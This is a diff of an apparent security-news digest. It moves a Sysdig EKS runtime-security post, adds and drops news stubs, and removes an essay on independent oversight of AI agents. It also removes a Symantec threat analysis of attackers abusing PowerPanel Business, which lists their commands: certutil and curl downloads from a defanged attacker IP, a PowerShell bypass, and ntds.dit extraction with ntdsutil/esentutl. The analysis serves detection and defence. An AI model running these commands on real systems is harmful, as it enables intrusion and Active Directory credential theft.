-Isolation is the strongest of those controls, but every restriction makes the agent less useful, and people will work around tools that can't do the job. The key is giving each agent the access its task needs and no more. Visibility then shows whether you've drawn that line in the right place, and if (or where) you can safely loosen the reins.
-
-Then there's the record of what an agent did. If it comes only from the agent, or from the harness running it (the framework the agent operates inside), it's only as reliable as the thing you're trying to oversee. The agent's own account is still worth having, because it shows what the agent set out to do. It just can't be the only record, because it's least reliable at the moment you need it most.
-
-So oversight needs two things outside the agent and its harness: a view of what actually happened on the system, and the ability to stop the agent and roll back when something looks wrong. Neither should depend on the agent cooperating.
-
-It helps to think about agents the way security teams think about people with privileged access. Insider threat programmes have long relied on observed behaviour over self-reporting, and the same principle applies to agents. Watch what the agent did, not what it says it did.
-
-Saying yes to more agents
-
-Done well, this lets an organisation approve more agents. Most organisations I talk to want to allow a wider range of agents, connected to more data sources, doing useful work. What usually holds them back is the worry that nobody would notice if an agent went somewhere or did something it shouldn't. Good visibility and effective guardrails deal with that worry, and once they're in place you can go faster.
-
-Take a coding agent that needs to read from a production database to debug an issue. Without controls, the safe answer is no. With a read-only role for that task, no access to anything else and a log of every query it runs, you can approve it.
-
-Visibility also changes the role security plays. I don't think security should have the final yes or no on which AI tools an organisation uses. A security team will naturally optimize for good security outcomes, sometimes at the expense of what the business is trying to do. The decision belongs with the data and AI function, or with a Chief AI Officer if you have one. Where neither exists yet, it sits best with whoever owns the AI adoption programme, often the CIO or CTO.
-
-Of course, security should be a clear voice at the table alongside the other stakeholders, and once a tool is approved, security still owns its guardrails.
-
-That voice simply carries more weight when it comes with evidence. Having an independent view of what agents are actually doing lets security tell the business, with some confidence, how far it's safe to go. And that’s a more useful role for security than being the final gate.
-
-Before approving your next agent
-
-Nobody I've spoken to has a complete answer yet to what replaces accountability for an agent. The closest I've found is a record of what the agent actually did, tied to the person who set it running, that the agent itself can't alter. Before approving your next agent, I'd challenge you to answer these questions:
-
-Do you know which agents and tools are in use across your organisation, including the ones nobody approved?
-
-Who has the final say on the next agent, and what does security need to show them to inform that call?
-
-Could you stop an agent mid-action without relying on it to cooperate?
-
-If an agent did something it shouldn't tomorrow, could you reconstruct what happened without relying on its own account?
-
-I'll be working through these questions with Richard Smith, Founder of Codification and Alessandro Lo Prete from Sysdig's Threat Research Team on the panel at Ground Truth: London on 9 December. If these questions are on your list too, come and join us.
 
 ### [Google will launch Android app verification requirement globally in January 2027](https://arstechnica.com/gadgets/2026/11/google-will-launch-android-app-verification-requirement-globally-in-january-2027/)
 2026-11-19 · Ars Technica Security
@@ -40105,6 +40323,10 @@ More than two-thirds (68%) of UK IT security executives claimed to feel caught b
 
 “The principles that make up the foundation of a good security program for securing human identities – just-in-time provisioning, least privilege, good credential hygiene and authentication – have to be applied to our new AI colleagues as well."
 
+### [MPs: UK falling behind on cyber-threats](https://news.google.com/rss/articles/CBMieEFVX3lxTE01M191WEVBMnpSS3UzblVlYmo3RjdvMUpnYUlEUzdHV0FfSnE5TmpOOVJHQTlBVllXTjlkcG1wZWdRcW8teWhXcFNSWUxHSFZsbVVfN2UweTRQNXFvYjlDNlN0clhIOTRuUnVfNTJiTmpmeTEwZGVObw?oc=5)
+2026-11-19 · Google News: NCC Group · NCC Group
+Evidence: aggregator · aggregator only · no text
+
 ### [How OpenAI’s Performance Factory keeps ChatGPT fast](https://openai.com/index/how-openai-performance-factory-keeps-chatgpt-fast)
 2026-11-19 · OpenAI Blog
 Evidence: first-party · single source · no text
@@ -40112,10 +40334,6 @@ Evidence: first-party · single source · no text
 ### [SonicWall urges customers to replace Gen 6 firewalls now](https://news.google.com/rss/articles/CBMilAFBVV95cUxOTGJBeUxSc2Q0OWV6LUZtdVJpckFFNEZLMGRLUWhEMjJuMDNwUmhiQkdSaEVVSVR1c3JwSVl5eGdYV0lLc0NWci1rUUVsSmFad0Q5WGtZQWNDQWN1VE9MRjUxWV9RV1RDRGtraFBoQk8wUDdETjBVTGxSTVNqSk5CWWFISUd3VEVmV3pKNFJablVEd2JW?oc=5)
 2026-11-19 · Google News: SonicWall · SonicWall
 Evidence: aggregator · single source · no text
-
-### [Recent outages call for businesses to return to fundamentals: Cybersecurity expert](https://news.google.com/rss/articles/CBMi0wFBVV95cUxQRGlhank4WGdCdmNYeERUcVRadlNDMUJQdDZ2VGJIS2NsUVVaVk5BVjRTMV9MYVVuNEpCcVVZU05RaXMxQUk1VUtVU2FKWURFWGcxLTFuUEtZZ2NZRURaWHNzUWpJdVJOa3Q4STAxMGRkM2xBa0dXZTAyZ1A1YklDWTRuLWNrR3ZvNDZtMHJGcm15VzJoeU9qS3I2VmI2N1pPbmdLZ2JsbDU0UEM3WFFyalhVZmpjbnVueC1CYWpGMnpwUnVST3hIb0JJLTRhMWxFZWk00gHYAUFVX3lxTE5WaEM2Vy1BbG1yYUxPWTlZLVVYeVB2TjR4V3EtTWw5S2g4RUs3eGROdEZNeHM5VG5CaUZ3M2hkaEtsU0tWLTFORnBjWlJkX2JZTzdud2lnWDdvQzBOREtlMGV2ZFJkTThMNGlIb3E5R2VZZnpsX0dUVllLd1B3TU1DZ3VCa3RCN1ZnX2ZEQkZrUGRiR3ZTT2RRbGM5N3lMNzhvNzg0ZTJUMklLdFdPQjFoNlQ1bTE1Yi1BT3JGa0FpZU9sSENyTGNOOG54c1NTdk8xZHh2RWI5bw?oc=5)
-2026-11-19 · Google News: SonicWall · SonicWall
-Evidence: aggregator · aggregator only · no text
 
 ### [AI readiness assessment: governance and controls for scale](https://news.google.com/rss/articles/CBMiqwFBVV95cUxNMk5OQnlVZlhYbVozTzRRVEtVN19PQkUwVlVwYzdLRXJIZEFuTXNyZG44Q3d3SWpHNGcyOUVldm1GRmljUS10dlpGZGNNZk1SekoyN3N5MVUtT0l6c3p2clFyLXplQklxdDhGdGNhMm9MOXlrSlVhV3I1cVZaNEROYVhoQmZXa1BHUjFVTk9qS0ptcmxaRVkzcjBwdWJNWWVMSEh2NDBmZkFPMHM?oc=5)
 2026-11-19 · Google News: EY · EY
@@ -41527,6 +41745,104 @@ The examples distinguish a casual “yes, tell me” from a more courteous equiv
 
 For more on pronunciation cues, personality, greetings, and interruption behavior, see the GPT-Live prompting guide. The voice agent evaluation guide covers how to turn your listening cases into a repeatable evaluation as you change voices, prompts, or models.
 
+### [Runtime security for Amazon EKS Auto Mode with Sysdig](https://www.sysdig.com/blog/runtime-security-for-amazon-eks-auto-mode)
+2026-11-19 · Falco / Sysdig Blog · Falco / Sysdig
+Evidence: first-party · single source · full text
+
+> Runtime security adds an extra layer of defense against exploits that static analysis or vulnerability scanners may miss, such as zero-days
+
+If you use Amazon Elastic Kubernetes Service (Amazon EKS) Auto Mode, you benefit from AWS-managed infrastructure, but you still need runtime security for your workloads. Amazon EKS Auto Mode lets AWS run your Kubernetes cluster infrastructure: compute, networking, storage, load balancing, and node patching. That removes a lot of toil. Because AWS operates the nodes for you in a managed model, nodes are identical, predictable, and immutable, with read-only root filesystems and strict security controls. This post covers what that means for runtime security, and how to deploy and use Sysdig Secure with EKS Auto Mode using Universal eBPF.
+
+What changes with Amazon EKS Auto Mode
+
+With standard EKS, AWS manages the control plane, and you manage the worker nodes. Auto Mode extends AWS's responsibility to the nodes and the core cluster capabilities:
+
+Compute provisioning, autoscaling, andconsolidation
+
+Pod and service networking, and load balancing
+
+Block storage integration and CoreDNS
+
+Node patching, replacement, and lifecyclemanagement
+
+Nodes are AWS-managed appliances: a locked-down, container-focused OS (Bottlerocket-based) with a read-only root filesystem and SELinux enforcement. Nodes are replaced regularly, so they never drift. See the Auto Mode documentation for the full list of managed components.
+
+Shared responsibility still applies
+
+AWS manages
+
+You manage
+
+Auto Mode EC2 instances and lifecycle
+
+Node OS patching and replacement
+
+Compute autoscaling and capacity
+
+Core networking, load balancing, storage
+
+AWS-managed cluster capabilities
+
+Application code, images, runtime configuration
+
+Workloads, availability, disruption budgets
+
+VPC design, subnets, routing, security groups
+
+IAM, Kubernetes RBAC, workload identities
+
+Vulnerabilities, secrets, policies, runtime behavior
+
+AWS's security guidance for Auto Mode and best practices cover the AWS side. This post covers the last row: what happens inside your workloads at runtime.
+
+Why Auto Mode needs a different agent approach
+
+Auto Mode nodes don't allow kernel module loading for security reasons. Because Bottlerocket fully supports eBPF (Extended Berkeley Packet Filter), Sysdig uses eBPF as the primary mechanism for runtime security. A Universal eBPF driver embedded in the Sysdig Host Shield (agent) enables a real-time approach to monitoring system activity safely within the kernel using system calls as a source of truth.
+
+Learn more about kernel-level security monitoring.
+
+Getting started
+
+Sysdig deploys as a Kubernetes workload, so it follows Auto Mode nodes as AWS adds and replaces them. Nothing runs on the host outside Kubernetes.
+
+Follow these steps to get set up:
+
+Create an Auto Mode cluster, or enable Auto Mode on an existing one, and connect with kubectl.
+
+Get your Sysdig access key and region from your Sysdig Secure tenant. Keep the key in a Kubernetes Secret, not in manifests.
+
+Install Sysdig with Universal eBPF. Use the Kubernetes onboarding workflow in Sysdig Secure (Host Shield for node-level protection, Cluster Shield for cluster-level components), and set:
+
+host: driver: universal_ebpf
+
+(See Understand Agent Drivers for requirements.)
+
+Make sure egress allows the Sysdig collector endpoints for your region.
+
+Verify. Run the following and confirm the active driver is Universal eBPF, and that events and Kubernetes metadata appear in Sysdig Secure.
+
+kubectl get pods -n <sysdig-namespace> -o wide # one Host Shield pod per node
+
+‍
+
+Trigger a detection in a non-production namespace, such as a shell in a pod or a file written to a monitored path, and watch it appear in Secure with cluster, namespace, and workload context. ‍
+
+Test node churn. Scale a workload out, let Auto Mode consolidate, and confirm new nodes pick up a Host Shield pod and keep reporting.
+
+Where Sysdig complements AWS-native controls
+
+Amazon GuardDuty, AWS Security Hub, EKS control-plane logging, network policies, and Pod Security Standards are recommended in an Auto Mode design. They cover the AWS and control-plane layers. Sysdig complements these controls with in-depth cloud workload protection. With Sysdig, security teams can apply runtime policies, investigate process activity, monitor file and workload behavior, and correlate events with Kubernetes context.
+
+Customizable detection rules are built on the industry-leading Falco engine. It allows you to monitor system calls to identify errant or suspicious events at the Linux kernel level. You can use the default threat detection rules in Sysdig Secure or easily customize rules to work with your unique threat model.
+
+The dynamic, short-lived nature of container workloads in a Kubernetes environment means static scanning and other traditional security measures may not detect threats that emerge at runtime. You need runtime security-the ability to monitor behavior in real time to quickly identify and address security issues for workloads running on Amazon EKS Auto Mode. For example, a compromised container might spawn an unexpected process or open a network connection that no vulnerability scanner would flag in advance. Runtime monitoring catches that behavior as it happens, with full Kubernetes context such as cluster, namespace, and workload identity.
+
+We recommend proper posture management, including thorough container vulnerability scanning. Runtime security adds an extra layer of defense against exploits that static analysis or vulnerability scanners may miss, such as zero-days. Runtime security matters for modern organizations because it helps protect workloads and data from unauthorized access, malicious or unintentional changes, and suspicious behavior that could indicate an attack.
+
+Try Amazon EKS Auto Mode with Sysdig
+
+The fastest proof of value is a small EKS Auto Mode cluster with Sysdig on Universal eBPF. Check that core detections and Kubernetes context work, then test the response and investigation workflows that matter to your team. Ready to get started? You can request a demo, check out the installation docs, or read more about Sysdig for Kubernetes here: Runtime-Driven Security for Containers & Kubernetes — A Practitioner’s Toolkit.
+
 ### [AI Classification: Turning Insights into Data Security Outcomes](https://www.varonis.com/blog/ai-classification-for-complete-data-security)
 2026-11-19 · Varonis Blog · Varonis
 Evidence: first-party · single source · full text
@@ -41688,104 +42004,6 @@ Varonis AI Classification: using context to drive outcomes
 Accurately discovering and understanding sensitive data is important. It’s the foundation. But reading data well was never the hard part. The catalyst in turning classification intelligence into security outcomes is context: knowing who has access, whether data is overexposed, why the data matters to the business, and whether action can be taken automatically and safely. With context and explainability, data classification can deliver real outcomes: a reduced blast radius and threat prevention. Varonis AI Classification is best-of-breed and goes beyond intelligence to deliver accurate, explainable, and actionable results at scale.
 
 That’s the outcome Varonis AI Classification is built to deliver.
-
-### [Runtime security for Amazon EKS Auto Mode with Sysdig](https://www.sysdig.com/blog/runtime-security-for-amazon-eks-auto-mode)
-2026-11-19 · Falco / Sysdig Blog · Falco / Sysdig
-Evidence: first-party · single source · full text
-
-> Runtime security adds an extra layer of defense against exploits that static analysis or vulnerability scanners may miss, such as zero-days
-
-If you use Amazon Elastic Kubernetes Service (Amazon EKS) Auto Mode, you benefit from AWS-managed infrastructure, but you still need runtime security for your workloads. Amazon EKS Auto Mode lets AWS run your Kubernetes cluster infrastructure: compute, networking, storage, load balancing, and node patching. That removes a lot of toil. Because AWS operates the nodes for you in a managed model, nodes are identical, predictable, and immutable, with read-only root filesystems and strict security controls. This post covers what that means for runtime security, and how to deploy and use Sysdig Secure with EKS Auto Mode using Universal eBPF.
-
-What changes with Amazon EKS Auto Mode
-
-With standard EKS, AWS manages the control plane, and you manage the worker nodes. Auto Mode extends AWS's responsibility to the nodes and the core cluster capabilities:
-
-Compute provisioning, autoscaling, andconsolidation
-
-Pod and service networking, and load balancing
-
-Block storage integration and CoreDNS
-
-Node patching, replacement, and lifecyclemanagement
-
-Nodes are AWS-managed appliances: a locked-down, container-focused OS (Bottlerocket-based) with a read-only root filesystem and SELinux enforcement. Nodes are replaced regularly, so they never drift. See the Auto Mode documentation for the full list of managed components.
-
-Shared responsibility still applies
-
-AWS manages
-
-You manage
-
-Auto Mode EC2 instances and lifecycle
-
-Node OS patching and replacement
-
-Compute autoscaling and capacity
-
-Core networking, load balancing, storage
-
-AWS-managed cluster capabilities
-
-Application code, images, runtime configuration
-
-Workloads, availability, disruption budgets
-
-VPC design, subnets, routing, security groups
-
-IAM, Kubernetes RBAC, workload identities
-
-Vulnerabilities, secrets, policies, runtime behavior
-
-AWS's security guidance for Auto Mode and best practices cover the AWS side. This post covers the last row: what happens inside your workloads at runtime.
-
-Why Auto Mode needs a different agent approach
-
-Auto Mode nodes don't allow kernel module loading for security reasons. Because Bottlerocket fully supports eBPF (Extended Berkeley Packet Filter), Sysdig uses eBPF as the primary mechanism for runtime security. A Universal eBPF driver embedded in the Sysdig Host Shield (agent) enables a real-time approach to monitoring system activity safely within the kernel using system calls as a source of truth.
-
-Learn more about kernel-level security monitoring.
-
-Getting started
-
-Sysdig deploys as a Kubernetes workload, so it follows Auto Mode nodes as AWS adds and replaces them. Nothing runs on the host outside Kubernetes.
-
-Follow these steps to get set up:
-
-Create an Auto Mode cluster, or enable Auto Mode on an existing one, and connect with kubectl.
-
-Get your Sysdig access key and region from your Sysdig Secure tenant. Keep the key in a Kubernetes Secret, not in manifests.
-
-Install Sysdig with Universal eBPF. Use the Kubernetes onboarding workflow in Sysdig Secure (Host Shield for node-level protection, Cluster Shield for cluster-level components), and set:
-
-host: driver: universal_ebpf
-
-(See Understand Agent Drivers for requirements.)
-
-Make sure egress allows the Sysdig collector endpoints for your region.
-
-Verify. Run the following and confirm the active driver is Universal eBPF, and that events and Kubernetes metadata appear in Sysdig Secure.
-
-kubectl get pods -n <sysdig-namespace> -o wide # one Host Shield pod per node
-
-‍
-
-Trigger a detection in a non-production namespace, such as a shell in a pod or a file written to a monitored path, and watch it appear in Secure with cluster, namespace, and workload context. ‍
-
-Test node churn. Scale a workload out, let Auto Mode consolidate, and confirm new nodes pick up a Host Shield pod and keep reporting.
-
-Where Sysdig complements AWS-native controls
-
-Amazon GuardDuty, AWS Security Hub, EKS control-plane logging, network policies, and Pod Security Standards are recommended in an Auto Mode design. They cover the AWS and control-plane layers. Sysdig complements these controls with in-depth cloud workload protection. With Sysdig, security teams can apply runtime policies, investigate process activity, monitor file and workload behavior, and correlate events with Kubernetes context.
-
-Customizable detection rules are built on the industry-leading Falco engine. It allows you to monitor system calls to identify errant or suspicious events at the Linux kernel level. You can use the default threat detection rules in Sysdig Secure or easily customize rules to work with your unique threat model.
-
-The dynamic, short-lived nature of container workloads in a Kubernetes environment means static scanning and other traditional security measures may not detect threats that emerge at runtime. You need runtime security-the ability to monitor behavior in real time to quickly identify and address security issues for workloads running on Amazon EKS Auto Mode. For example, a compromised container might spawn an unexpected process or open a network connection that no vulnerability scanner would flag in advance. Runtime monitoring catches that behavior as it happens, with full Kubernetes context such as cluster, namespace, and workload identity.
-
-We recommend proper posture management, including thorough container vulnerability scanning. Runtime security adds an extra layer of defense against exploits that static analysis or vulnerability scanners may miss, such as zero-days. Runtime security matters for modern organizations because it helps protect workloads and data from unauthorized access, malicious or unintentional changes, and suspicious behavior that could indicate an attack.
-
-Try Amazon EKS Auto Mode with Sysdig
-
-The fastest proof of value is a small EKS Auto Mode cluster with Sysdig on Universal eBPF. Check that core detections and Kubernetes context work, then test the response and investigation workflows that matter to your team. Ready to get started? You can request a demo, check out the installation docs, or read more about Sysdig for Kubernetes here: Runtime-Driven Security for Containers & Kubernetes — A Practitioner’s Toolkit.
 
 ### [Cato CTRL Threat Brief on How Java4Shell Turns Base64 Decoding Into an Enterprise Risk](https://www.catonetworks.com/blog/cato-ctrl-threat-brief-on-how-java4shell-turns-base64-decoding-into-an-enterprise-risk/)
 2026-11-18 · Cato Networks Blog · Cato Networks
@@ -42084,316 +42302,6 @@ A reliable rollback or undo for any action (40%)
 “Most teams start the same way: one agent, one long prompt telling it to act like a Level 1 analyst, and a pile of tools bolted on. Then it meets a real alert queue, and you find out a single prompt can’t carry an entire triage process. In my view, this is why distrust of agent outputs is highest for teams with just one use case,” Tim Leehealy, co-founder and president, Strike48, told Infosecurity.
 
 “I’d argue the models are mature enough. What’s immature is how most teams use them. The SOC teams that get to agent autonomy break the work into narrow jobs and fixed, deterministic workflow steps.”
-
-### [Designing for Resilience in the AI Era](https://www.proofpoint.com/us/newsroom/news/designing-resilience-ai-era)
-2026-11-18 · Proofpoint Blog · Proofpoint
-Evidence: first-party · single source · no text
-
-### [Behind the Power Outage: Unmasking a New Intrusion Vector in Enterprise Infrastructure Tools](https://www.security.com/threat-intelligence/power-management-software-attack-vector)
-2026-11-18 · Broadcom/Symantec Blog · Secureworks
-Evidence: first-party · single source · full text
-
-> Significance In this attack, we have seen how attackers abused the legitimate documented features of a widely used and trusted application, CyberPower’s PowerPanel Business...
-
-Stage 3: Use the channel as a general remote shell
-
-As expected, the attacker did not use their access for triggering actions from power events. Instead, they just used it to run arbitrary commands. Each command below was executed by the PPB service through cmd.exe.
-
-Command run by ppbed.exe → cmd.exe
-
-Purpose
-
-certutil -urlcache -f http://84[.]200[.]205[.]145/ NUL
-
-Test that the DC can reach the attacker's server
-
-certutil -decode C:\Windows\Temp\dt.exe.b64 C:\Windows\Temp\dt.exe
-
-Decode a staged binary
-
-curl.exe -v -m 25 http://84[.]200[.]205[.]145:55557/junk50k.bin -o C:\Windows\Temp\junk.bin
-
-Ingress Tool Transfer
-
-certutil -hashfile C:\Windows\Temp\wupd.exe MD5
-
-Verify a download
-
-C:\Windows\Temp\hello.exe
-
-Payload Execution
-
-powershell -ep bypass -c "....EntryPoint.Invoke(…)" (from ppgxrte.cmd)
-
-Reflective load of the same assembly
-
-certutil -decode …\rs.b64 …\rs.ps1
-
-Stage a PowerShell script
-
-netstat -an
-
-List connections
-
-certutil -decode …\bde_l.b64 …\bde_local.ps1
-
-Stage another PowerShell script
-
-dt.exe, wupd.exe and hello.exe were each downloaded from hxxp://84[.]200[.]205[.]145:55556/ as dt.bin, wupd.bin and hello.bin. wupd.exe is detected as MSIL.Killav!gen1, a .NET antivirus killer. The base64 blob in the PowerShell command decodes to a 4,096-byte .NET PE, byte-identical to hello.exe (SHA-256 d8ae46604dc4eab411977764bd923af686aea117fb33304520d928f1d382ef0e), whose only function is to print a greeting. It serves as a test to show that the reflective-load path works.
-
-Stage 4: Collect the Active Directory database, revising the scripts until it works
-
-The attackers were seen iteratively developing their data collection scripts on the fly. Scripts were executed, and results logged and checked, before further changes were made and executed again. Several iterations were made until the script achieved the required results.
-
-Script (staged via extcmd)
-
-Purpose
-
-ppskbcx.cmd
-
-Exports a copy of the Active Directory database (ntds.dit) using ntdsutil
-
-ppgxrte.cmd
-
-Load an embedded .NET program into memory
-
-ppgtpui.cmd
-
-Changes to run in the background with output sent to a log file
-
-ifm.cmd
-
-The same ntdsutil export
-
-ifm2.cmd
-
-The same export, plus a log file and a “done” marker file
-
-ifm3.cmd
-
-The same export, with a timestamp, tool check, and exit code written to the log
-
-ppotuff.cmd
-
-Saves the SYSTEM registry hive, then copies ntds.dit from a shadow copy with esentutl
-
-ifm4.cmd, ppinthw.cmd
-
-Copy ntds.dit from a shadow copy with esentutl
-
-The cycle of writing a script, uploading it, running it, checking results and then adjusting, bears the hallmarks of an interactive operation with a human at the keyboard. The pivot from ntdsutil ifm to esentutl /vss enables the attacker to copy a locked ntds.dit file via the Volume Shadow Copy service instead.
-
-Stage 5: Launch an implant from the same channel
-
-After the collection scripts are finished, PowerShell was used to start C:\Windows\System32\config\systemprofile\AppData\Local\50679f292a1\upnpcont.exe. The process lineage is: ppbed.exe → cmd.exe → powershell.exe → upnpcont.exe.
-
-The file upnpcont.exe is a name associated with a Microsoft UPnP component. It does not belong to a SYSTEM profile directory. It was observed loading atl.dll from the same directory with an unknown reputation. This pattern of using an old, trusted executable paired with an unknown DLL in a user-profile path is the typical pattern of the DLL side-loading technique.
-
-Processes spawned by the implant keep ppbed.exe as the root of their lineage. The command, vssadmin create shadow /for=C: and the later robocopy collection task ran from this chain: vssadmin.exe ← powershell.exe ← upnpcont.exe ← powershell.exe ← cmd.exe ← ppbed.exe ← services.exe.
-
-Significance
-
-In this attack, we have seen how attackers abused the legitimate documented features of a widely used and trusted application, CyberPower’s PowerPanel Business edition, to enable them to execute commands, while masquerading as the application itself. The command execution feature in its console enables admins to run scripts to handle power failures, but this feature is a double-edge sword that can be abused by attackers. It simply accepts a script, stores it, and runs it as SYSTEM through a signed service on a server that often sits in a privileged position.
-
-In this case, the attacker's tooling was almost entirely reliant on built-in Windows tools (certutil, ntdsutil, esentutl, reg, vssadmin, robocopy, wmic), along with a side-loaded implant, so defenders need to check the parent process for a meaningful indicator.
-
-What this attack shows is that UPS, power-management, and other infrastructure software should be treated like any other potentially dual-use RMM product; used with network restrictions, unique credentials, vigilant patching, and process-level monitoring.
-
-While we have not attributed this activity to a known actor, the interactive development of a data collection script during the attack points to a threat actor with live-human presence at the keyboard. Motivations of the attackers are unclear as no exfiltration or final payload such as ransomware was seen.
-
-Recommendations
-
-Locate all PPB console instances and restrict TCP port 3052 to named administrator hosts. Do not expose it to the internet, other servers, or user networks.
-
-Change the default administrator password, ensure patches are up to date
-
-Audit extcmd and temp\profile\extcmd paths on every PPB host and compare them with the product defaults. Treat any unknown scripts as hostile and review the console's event-to-command assignments.
-
-Review the techniques and indicators in this document. If you find them, assume Active Directory credentials are exposed and plan a krbtgt reset and wider credential rotation.
-
-Treat machines running power-management software as high-value assets and defend accordingly.
-
-Protection
-
-If an IOC is malicious and the file is available to us, Symantec Endpoint products will detect and block that file.
-
-Indicators of Compromise
-
-File indicators
-
-22b8f2776f1c941d8240ee4243da537147f8d2ee4d859a68038335da7b0d7688 – ppskbcx.cmd (ntdsutil ifm)
-
-04206431c83d1d81726e56fffb5166c0a7f138eb366e5aa918dee54af1ef22b5 – ppgtpui.cmd (ntdsutil ifm, background with log)
-
-899f072c505e56ed65b4ea5d64ab3bc0f98c39366b2c413c988551843e729451 – ppgxrte.cmd (reflective .NET load)
-
-76670eaadda9806c9aefa91c2ee4f2a33dcf8124574721a6ff072f19e7c03514 – pppwngl.cmd (reflective .NET load with try/catch)
-
-839300af16b7117adf05751e1847e1e026146d388cc328a179ba799eb1c9c229 – ppotuff.cmd (reg save, esentutl /vss)
-
-2776cfcdd46264043b823adaf37e0c85d0efd3b46d5fdbb72219535061d44b86 – ppinthw.cmd (esentutl /vss)
-
-1949894c26e03d6f15ed7f4393a89dbd52f8acc62959d3d5e4f695d6a19c6d9c – upload_[RANDOM].tmp (Tomcat upload temp file)
-
-AD collection scripts
-
-cbd790d052a57d18f1cd58fe4c9887340eec5d38bfae105caf0d222f30a856d5 – ifm.cmd
-
-c3f6aa4dc9cdbcd2cfdacd18e59e0c1af0406d59d1f81cd962ac3cde60626ee8 – ifm.cmd
-
-b0d382443411a7986ce7eda473c3e8ed787de9083db71deb4ea0539ed74c0c25 – ifm.cmd
-
-9abbcb4ac9a98690c666a2e843facf62af773d078db40570f08f052b0e42003f – ifm2.cmd
-
-c2454052f49e43226f69413ce58ba0bb3a2d89e7a52f32ef8adbf0961bb838c2 – ifm3.cmd
-
-8ee88ef957597fd4788ae9da4463dcbecec0f1969e6573204f4263f99f46b125 – ifm4.cmd
-
-Staged tools and loaders
-
-3d73d5342a11dce35081e70a4ea75d39ad65bc6d480337bd33c1d2e0ba4090ee – dt.exe
-
-12e716f48875befa978ff4a78a0b99a18b1809fc5bcc34c761158875da611aa8 – dt.exe
-
-bdea608430fbf6384ce518a542af3e0e69a685980ef826f7db3de20d4c835e26 – wupd.exe
-
-d8ae46604dc4eab411977764bd923af686aea117fb33304520d928f1d382ef0e – hello.exe
-
-Implant and side-loaded DLL
-
-5b2285f788eec4d17bf18d85795d457f40f7598bbab2697919f5810f54a9c3fe – upnpcont.exe
-
-d4032e61aa9ef01a5a174a90beffa5a27dd21b36e653ce5304907787554b7d95 – atl.dll
-
-### [The silent consensus](https://openai.com/index/the-silent-consensus)
-2026-11-18 · OpenAI Blog
-Evidence: first-party · single source · no text
-
-### [Watchdog Warns UK Government Is Falling Short on Risk Management](https://www.infosecurity-magazine.com/news/watchdog-government-risk/)
-2026-11-18 · Infosecurity Magazine
-Evidence: press · single source · full text
-
-> The spending watchdog published its report, Risk management in government: improving capability and decision making, on November 18
-
-The number of chief risk officers (CROs) in UK government has more than doubled over the past decade, but most industry professionals working in Whitehall believe they lack influence, according to a new National Audit Office (NAO) report.
-
-The spending watchdog published its report, Risk management in government: improving capability and decision making, on November 18.
-
-It noted that effective risk management is important in helping to manage fast emerging risks, like the recent PHP vulnerabilities, which have the potential to disrupt public services and lead to costly recovery work.
-
-It can also “help public bodies make better decisions, adapt to uncertainty and take well-managed risks to innovate and improve services,” the NAO argued.
-
-However, 58% of risk professionals it polled claimed they are typically brought in too late to shape decisions.
-
-“We found limited evidence of major decisions or organizational direction changing because of input from risk professionals,” the report noted. “In hierarchical organizations, the often low seniority of those leading risk teams can also restrict their access to senior decision-making forums.”
-
-Read more on risk management: 75% CISOs Fear Executives Don’t Understand Cybersecurity Risks Employees Face
-
-In the cyber sphere, a lack of skills and awareness are undermining efforts to embed risk more fully in decision making, the report found.
-
-For example, Audit and Risk Assurance Committees (ARACs) should provide independent advice and challenge the board and accounting officer. But the report noted that “skills gaps among committee members in evolving areas such as cybersecurity” are constraining their effectiveness.
-
-Additionally, leaders don’t always understand the cyber risks outlined in risk registers “or recognize how they relate to their strategic objectives,” the NAO said.
-
-Many government departments are at least defining their risk appetite, but less than half (47%) of those polled said this actually informs decisions. In June 2026, most reported that the majority of their principal risks were outside their stated tolerance.
-
-“Legacy technology and specialist staff shortages may constrain departments’ ability to bring cybersecurity risks within appetite,” the report noted.
-
-In many cases, the result is that known risks aren’t being addressed promptly. The NAO highlighted the case of the British Library, which had already identified risks from growing third-party access to IT systems, but was breached before planned changes were implemented.
-
-Risk Management Critical in Interconnected Environment
-
-Progress is being made, but is uneven across government, with many bodies not making use of performance information, early warning indicators, or assurance mapping to monitor risk management efforts, the report argued.
-
-This is more important than ever given today’s “complex and interconnected” risk environment, it said.
-
-Only a continuous approach to risk monitoring and improvement will do, the NAO argued. This means ensuring risk registers are “robust and ‘living documents’ that reflect significant risks,” it said.
-
-"The past few years have highlighted the scale and complexity of the risks facing government and how quickly they can escalate into crises, with lasting consequences for public services,” said Gareth Davies, head of the NAO.
-
-“Whilst it has made good progress, the government must now put risk management at the heart of how it plans, spends and delivers, making sure that senior leaders are equipped to spot vulnerabilities early and to take well-manged risks to improve public services. This will become ever more important as more decisions and public spending are devolved.”
-
-### [How EY teams built a Client Zero model with IBM Apptio | EY - US](https://news.google.com/rss/articles/CBMikwFBVV95cUxNbmUtdWNBOWxOQTNVdVdxSEJfWWZZM0dKV05aSTdvTWJFNXFsVVAwMzZFY185TDRCRzhtRDU1am9lYVowTU1Bd2lMMWwtWk4wcXpabjlSWUx1SnlRMGg3MzJBVWMwaGxteWFpMUR1dXVUaVFIY3RnRVEtTjJyUmN3WUozMk8yemhLcTB5N1BnRktSdFk?oc=5)
-2026-11-18 · Google News: EY · EY
-Evidence: aggregator · aggregator only · no text
-
-### [Research acceleration: The jagged frontier](https://openai.com/index/research-acceleration-jagged-frontier)
-2026-11-18 · OpenAI Blog
-Evidence: first-party · single source · no text
-
-### [Inside the Codex sandbox](https://openai.com/index/inside-the-codex-sandbox)
-2026-11-18 · OpenAI Blog · Bitdefender
-Evidence: first-party · single source · no text
-
-### [How Sumitomo Life’s leaders helped teams adopt ChatGPT Enterprise](https://openai.com/business/customer-stories/sumitomo-life)
-2026-11-18 · OpenAI Blog
-Evidence: first-party · single source · no text
-
-### [11 Red Team & Adversary Emulation Services: The 2026 Buyer’s Verdict Guide](https://news.google.com/rss/articles/CBMiY0FVX3lxTFBIS0IyWjY2MGxIZzk0blpld2xrbk10eTgzRWhmM2ZWemg1c19WSDBPX3ZMRVQ0WWRsSTlpRmp2TnB5TTBMRE5pR1c4YzZQakpFT1c2cXIzTkdraUJWWGRhc0Zqd9IBaEFVX3lxTE9qTG1pZFJPeUE3OC1jQzJHRmd3djc4WVVncXN4WTB5cnFoNWZlZGpPbm5PN1AxLVpHcEN3RVN4d3BfdGJnbXVROTFkX1ZUa29ieFRpSk1TWE55eWhOZm9kY21fRFRsN2lB?oc=5)
-2026-11-18 · Google News: NCC Group · NCC Group
-Evidence: aggregator · aggregator only · no text
-
